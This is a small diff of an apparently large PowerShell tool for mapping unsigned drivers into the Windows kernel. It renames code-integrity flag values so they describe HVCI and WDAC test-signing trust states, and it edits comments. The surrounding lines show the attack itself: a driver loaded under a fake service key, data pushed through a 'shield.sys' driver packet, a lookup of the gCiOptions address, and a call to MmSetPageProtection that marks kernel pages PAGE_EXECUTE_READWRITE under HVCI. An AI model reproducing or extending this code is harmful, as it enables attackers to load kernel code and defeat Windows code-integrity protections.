@@ -5781,9 +5781,9 @@ enum CodeIntegrityOptions {
     HvciIumEnabled          = 0x4000      # HVCI IUM (Isolated User Mode)
     HvciKmciEnabled         = 0x8000      # HVCI Kernel-Mode CI
     HvciKmciStrictMode      = 0x10000     # HVCI strict mode
-    unknown_0x200000        = 0x200000    # (unknown purpose)
-    unknown_0x800000        = 0x800000    # (unknown purpose)
-    unknown_0x1000000       = 0x1000000   # (unknown purpose)
+    HvciDisableAllowed      = 0x200000    # VTL1 HVCI option 0x40 policy allows disabling HVCI
+    TestCertTrustedByPolicy = 0x800000    # WDAC policy trusts MS IT Test Code Signing CA 3
+    TestSignTrustedByPolicy = 0x1000000   # TestSign boot option OR WDAC policy trusts NT5 Crypto EKU
 }
 function Get-gCiOptionsAddress {
     param (
@@ -6059,7 +6059,7 @@ function Invoke-Driver {
         [string]$DriverName = "MappedDriver",
         [string]$RegistryPath = "\Registry\Machine\System\CurrentControlSet\Services\Fake",
 
-        [string]$DeviceName,                # e.g. "AdvCare” opens handle after mapping
+        [string]$DeviceName,                # e.g. "AdvCare opens handle after mapping
         [string]$DevicePrefix = '??',       # namespace prefix: '??' (default) or 'Device'
 
         [int]$ChunkSize = 0x400,   # shield.sys packet is 0x450, data at 0x50 max 0x400 (1KB)
@@ -6429,12 +6429,12 @@ function Invoke-Driver {
 
         # ==============================================================
         # PHASE 5.5 -- Flip pages to executable (Win11/HVCI only)
-        # MmSetPageProtection talks to the hypervisor’ EPT gets X bit
+        # MmSetPageProtection talks to the hypervisor EPT gets X bit
         # ==============================================================
 
         if ($osBuild -ge 22000) {
             $State.Phase = 'PHASE5_5_SET_PROTECTION'
-            Log "PHASE 5.5: MmSetPageProtection’ PAGE_EXECUTE_READWRITE..."
+            Log "PHASE 5.5: MmSetPageProtection PAGE_EXECUTE_READWRITE..."
 
             $ProtRVA = Resolve-SymbolFromPdb -FunctionName MmSetPageProtection
             $ProtVA  = [Int64]($KernelBase + $ProtRVA)
